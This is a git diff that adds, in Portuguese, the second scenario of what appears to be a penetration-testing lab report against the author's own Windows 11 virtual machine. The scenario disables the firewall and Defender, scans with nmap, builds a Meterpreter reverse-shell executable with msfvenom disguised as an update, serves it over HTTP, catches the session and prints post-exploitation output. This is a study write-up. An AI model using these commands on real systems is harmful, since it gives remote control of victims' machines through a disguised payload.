@@ -176,3 +176,124 @@ eth0      Link encap:Ethernet  HWaddr 08:00:27:88:53:2c
 Evidência: `evidencias/cenario1/04-pos-exploracao.png`
 
 O comando `id` retornou UID igual a zero, o que comprova o comprometimento total do alvo, uma vez que o acesso foi obtido já no nível máximo de privilégio do sistema. O comando `hostname` retornou `metasploitable` e o `ifconfig` apresentou o endereço `192.168.10.10` na interface `eth0`, confirmando que o shell estava em execução dentro da máquina virtual alvo e não na estação atacante.
+
+## 5. Cenário 2. Comprometimento de Estação de Trabalho (Windows)
+
+> Alvo de laboratório: estação Windows 11, versão 24H2, endereço 192.168.10.30, em máquina virtual de propriedade do autor, dentro da mesma rede interna isolada.
+
+A conectividade entre a estação atacante e o alvo foi previamente confirmada por teste de ping a partir do próprio Windows em direção ao Kali, com os quatro pacotes respondidos sem perda.
+
+Evidência: `evidencias/cenario2/00-ping-rede-isolada.png`
+
+### 5.1 Preparação do Alvo
+
+Por se tratar de um alvo de laboratório controlado pelo próprio autor, as proteções nativas do Windows foram temporariamente desativadas para permitir a demonstração do vetor de estudo. Em um cenário real essas proteções permaneceriam ativas, como discutido na Seção 6. Pelo Prompt de Comando com privilégio administrativo, o firewall foi desligado nos três perfis.
+
+```
+netsh advfirewall set allprofiles state off
+```
+
+Em seguida, pela central de Segurança do Windows, foram desativadas a proteção contra violação, a proteção em tempo real, a proteção fornecida pela nuvem e o envio automático de amostras do Microsoft Defender. A desativação da proteção contra violação foi feita em primeiro lugar, pois sem isso as demais seriam reativadas automaticamente.
+
+Evidências: `evidencias/cenario2/01b-defender-tamper-off.png` (desativação da proteção contra violação) e `evidencias/cenario2/01-defender-desativado.png` (demais proteções do Defender desativadas).
+
+### 5.2 Reconhecimento e Varredura
+
+O alvo foi submetido a varredura a partir do Kali.
+
+```bash
+sudo nmap -sV -O -n -Pn 192.168.10.30
+```
+
+Evidência: `evidencias/cenario2/02-nmap-windows.png`
+
+A varredura retornou todas as mil portas analisadas em estado filtrado, sem resposta, indicando que a estação não expunha serviços de rede exploráveis de forma direta. Esse resultado determinou a estratégia de estudo descrita a seguir.
+
+### 5.3 Vetor de Intrusão Selecionado
+
+Diante da ausência de serviços expostos, foi adotada a técnica de shell reverso por meio da geração e execução de um artefato. Em vez de buscar uma porta de entrada no alvo, o método faz com que o próprio alvo estabeleça uma conexão de retorno até a estação atacante, o que contorna a proteção que o firewall oferece contra conexões de entrada. O vetor depende, portanto, da execução voluntária do artefato pelo usuário, o que o torna também um exemplo didático de engenharia social.
+
+| Campo | Valor |
+|-------|-------|
+| Técnica | Shell reverso via payload Meterpreter |
+| Payload | windows/x64/meterpreter/reverse_tcp |
+| Ferramentas | msfvenom e Metasploit Framework com o módulo multi/handler |
+
+### 5.4 Geração do Artefato
+
+O artefato executável foi gerado no Kali com o msfvenom. O parâmetro LHOST aponta para o endereço do Kali, que recebe a conexão de retorno, e o parâmetro LPORT define a porta de escuta. O arquivo recebeu um nome de aparência inofensiva para representar o componente de engenharia social do vetor.
+
+```bash
+msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.10.20 LPORT=4444 -f exe -o /home/kali/atualizacao.exe
+```
+
+A geração produziu um executável de 7680 bytes.
+
+Evidência: `evidencias/cenario2/03-msfvenom-payload.png`
+
+### 5.5 Entrega e Execução
+
+Dentro da rede isolada, o artefato foi disponibilizado por um servidor HTTP temporário iniciado no Kali, no diretório que continha o arquivo.
+
+```bash
+python3 -m http.server 8000
+```
+
+A partir do navegador da estação Windows, o arquivo foi obtido pelo endereço do Kali na rede isolada.
+
+```
+http://192.168.10.20:8000/atualizacao.exe
+```
+
+Evidência: `evidencias/cenario2/03b-download-artefato.png`
+
+Antes da execução, foi preparado no Kali o ouvinte responsável por receber a conexão de retorno, por meio do módulo multi/handler do Metasploit, configurado com os mesmos parâmetros do payload.
+
+```
+msfconsole -q
+use exploit/multi/handler
+set PAYLOAD windows/x64/meterpreter/reverse_tcp
+set LHOST 192.168.10.20
+set LPORT 4444
+run
+```
+
+Com o ouvinte ativo, o artefato foi executado na estação Windows. No mesmo instante o Kali recebeu a conexão de retorno e estabeleceu uma sessão Meterpreter interativa com o alvo.
+
+Evidência: `evidencias/cenario2/04-meterpreter-sessao.png`
+
+### 5.6 Pós-exploração
+
+Com a sessão estabelecida, foram executados comandos de leitura para comprovar o controle do sistema e o nível de privilégio obtido.
+
+```
+sysinfo
+getuid
+ipconfig
+```
+
+As saídas obtidas foram as seguintes.
+
+```
+sysinfo
+Computer        : TARGET-WIN-11
+OS              : Windows 11 24H2+ (10.0 Build 26300)
+Architecture    : x64
+System Language : en_US
+Domain          : WORKGROUP
+Logged On Users : 2
+Meterpreter     : x64/windows
+
+getuid
+Server username: TARGET-WIN-11\VM User
+
+ipconfig
+Interface 6
+Name            : Intel(R) PRO/1000 MT Desktop Adapter
+IPv4 Address    : 192.168.10.30
+IPv4 Netmask    : 255.255.255.0
+```
+
+Evidência: `evidencias/cenario2/05-pos-exploracao-windows.png`
+
+O comando `sysinfo` confirmou a identidade e a versão do sistema operacional comprometido. O comando `getuid` indicou que a sessão foi obtida no contexto do usuário `VM User` da estação. O comando `ipconfig` apresentou o endereço `192.168.10.30` na interface de rede, confirmando que a sessão correspondia à máquina virtual alvo pretendida.
